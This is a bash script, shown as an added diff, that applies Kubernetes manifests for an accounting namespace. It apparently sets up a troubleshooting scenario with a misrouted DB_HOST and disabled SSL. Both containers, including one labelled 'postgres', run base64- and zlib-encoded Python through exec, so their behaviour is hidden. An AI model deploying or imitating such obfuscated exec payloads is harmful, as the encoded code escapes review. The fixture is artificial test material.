@@ -1,0 +1,161 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+kubectl apply --server-side --field-manager=accounting-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: accounting
+  labels:
+    team: finance-platform
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: postgres-primary
+  namespace: accounting
+  labels:
+    app.kubernetes.io/name: postgres-primary
+spec:
+  selector:
+    app.kubernetes.io/name: postgres-primary
+  ports:
+  - name: postgres
+    port: 5432
+    targetPort: postgres
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: postgres-primary
+  namespace: accounting
+  labels:
+    app.kubernetes.io/name: postgres-primary
+    app.kubernetes.io/component: database
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: postgres-primary
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: postgres-primary
+        app.kubernetes.io/component: database
+    spec:
+      containers:
+      - name: postgres
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNpVkU1rwzAMhu/+FcJQsKGEsnaDFXrZGO1g0NL2WAheojRmiZ3JTrr++9npxxb5Yr+SHlmSrhtLHqxj+nJzNvtC75A6JMY26+0eFqCNF9YlaDpN1iRH9IJvltHJx8AfZ9MHLiVjLKuUc7AS/yHJi3K4xe8WnV8pk1dIcs4gWI4FlL0iHFbFVY3m6fz3iBb9CV0giUPvdY229WI6kYO4U6krHEYTZp2YTZ6f5BAZrQnfvYv4k2HjYb17I7I0DO4Db/3thv3tS0KVa3Pcv252vXStpKrKnlLC1mGq8pww5C5gTy1e2ldYW5P6Pv3uYayhOG7+sV7OASrtPJoAB2vgfdPN4EY68EnSn0PYQb+6Uc5hBHErYyiq1pWLSJRDYK68+gwbAXcO5Bq0g1j/DN6CyvoJZNYYzLy2xvEhaScED1IsIcewkkk/grSwhKFtIdkv2eK0Xw==')))"]
+        ports:
+        - name: postgres
+          containerPort: 5432
+        readinessProbe:
+          tcpSocket:
+            port: postgres
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 256Mi
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: postgres-legacy
+  namespace: accounting
+  labels:
+    app.kubernetes.io/name: postgres-legacy
+spec:
+  selector:
+    app.kubernetes.io/name: postgres-legacy
+  ports:
+  - name: postgres
+    port: 5432
+    targetPort: 5432
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: reconciler-config
+  namespace: accounting
+  labels:
+    app.kubernetes.io/name: reconciler
+data:
+  DB_HOST: postgres-primary
+  DB_PORT: "5432"
+  DB_NAME: ledger
+  BATCH_SIZE: "500"
+EOF
+
+sleep 5
+
+kubectl apply --server-side --field-manager=accounting-deploy -f - <<'EOF'
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: reconciler
+  namespace: accounting
+  labels:
+    app.kubernetes.io/name: reconciler
+    app.kubernetes.io/part-of: ledger
+spec:
+  replicas: 2
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: reconciler
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: reconciler
+        app.kubernetes.io/part-of: ledger
+    spec:
+      containers:
+      - name: reconciler
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNp9VE2PmzAQvfMrRkiRTIUo2m2kFVUOm25aemh3teHUqkIGhoCW2NR2klZV/3vHZpOQLa0vwZ6v997MpN32UhlojOkjjWqPymuHJ6mPX1qWT2iON9Mo5FUrNqeHdouel96vM1hQVIRi3yopog0a5t8tc2vxQ/A7WfKukdr4gfdw/2i9W2HYRIS12oj5m+srPwi8u+Xn20+r6ezW4rJjtUFFqZe32bt0wte95+uPX5z7PI7JVxtukHx/+fLJT+A97zT+9jyvwho6KXsWJB7Q6ZVF6isspSjbDhVQpDIkQgJVsZjpZFa9nmkouCkbuvowA2Z5h2C5hDAwCMGBCEKou51uFpnaYeAKHBrKCvY+FLTHqJ/niz2akA69iErqgcGc4AgsTSsFG5Wj/LYncmcW18FlhqjspEZ2+drWIKQBJ8ZXq8S3y7ojBZ4LYgVGgqP9guoEt1Pxc34iYu3eRIWTxtWgJsiaCgEKo1p0wjoNp8vgjxJ7Ayv3Q6oAp8jkPyhcx6dgVNzwgmuEs8RQcweLOd5BQrDegkJqE80BjTLM/+47/kMP259Id4g9mwc0cGXHtYaUjfYwWlL5NMseHvH7DrVJuaho8p4n0k5oJfMPq4xp7OrgTNJeKYWocoW6l4LafRXHtslj6ki8YR6P5sPF2bCG1huVZi9Mh5rYRwfVGmSFTTKZsjgrtxN8T4rxokNatRPqTm7yLWrNN+igh/CKj+D3JAQJcvqXiTL3xWjfaI0XditDqDhupRg0jdwqEtqxdtkx3Aq4dm+M+bT4N/FNTD1Jg8Ezr6VCawy8P/9OfwU=')))"]
+        envFrom:
+        - configMapRef:
+            name: reconciler-config
+        env:
+        - name: LOG_LEVEL
+          value: info
+        - name: DB_HOST
+          value: postgres-legacy
+        - name: DB_SSLMODE
+          value: disable
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          httpGet:
+            path: /healthz
+            port: http
+          initialDelaySeconds: 5
+          periodSeconds: 10
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+EOF
